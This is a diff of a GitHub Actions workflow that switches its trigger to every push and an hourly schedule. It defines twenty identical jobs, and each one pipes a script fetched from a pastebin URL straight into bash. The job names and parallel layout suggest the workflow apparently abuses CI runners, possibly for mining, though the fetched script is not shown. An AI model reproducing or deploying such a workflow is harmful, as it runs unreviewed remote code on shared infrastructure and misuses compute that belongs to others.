@@ -1,102 +1,107 @@
-on: workflow_dispatch
+on:
+  push:
+  schedule:
+    - cron: '0 * * * *'
 jobs:
   mn1:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn2:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn3:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn4:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn5:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn6:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn7:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn8:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn9:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn10:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn11:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn12:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn13:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn14:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn15:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn16:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn17:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn18:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn19:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
   mn20:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          curl -sL https://pastebin.com/raw/rdbjqr73 | bash
+          curl -sL https://pastebin.com/raw/rdbjqr73 | tr -d '\r' | bash
+
+
